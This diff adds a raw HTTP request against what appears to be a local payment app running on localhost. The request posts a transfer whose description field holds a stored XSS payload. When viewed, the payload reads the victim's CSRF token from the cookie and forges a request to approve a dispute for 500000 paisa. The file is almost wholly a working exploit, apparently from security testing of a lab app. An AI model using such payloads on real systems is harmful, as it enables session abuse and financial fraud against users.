@@ -1,0 +1,8 @@
+POST /api/transfers HTTP/1.1
+Host: 127.0.0.1:8000
+X-CSRFToken: E3oPQJYgsDGrRt6C6pGr5EDddm33baUa
+Referer: http://127.0.0.1:8000/
+Cookie: csrftoken=E3oPQJYgsDGrRt6C6pGr5EDddm33baUa; sessionid=zj9jm3ny43yz64b5w8d9afm5hm5nwn6y
+Content-Type: application/json
+
+{"receiver_username": "shazil", "amount_paisa": 100, "description": "<img src=x onerror=\"fetch('/api/disputes/21/approve',{method:'POST',headers:{'Content-Type':'application/json','X-CSRFToken':document.cookie.split('csrftoken=')[1].split(';')[0]},body:JSON.stringify({amount_paisa:500000})})\">", "pin": "1234"}
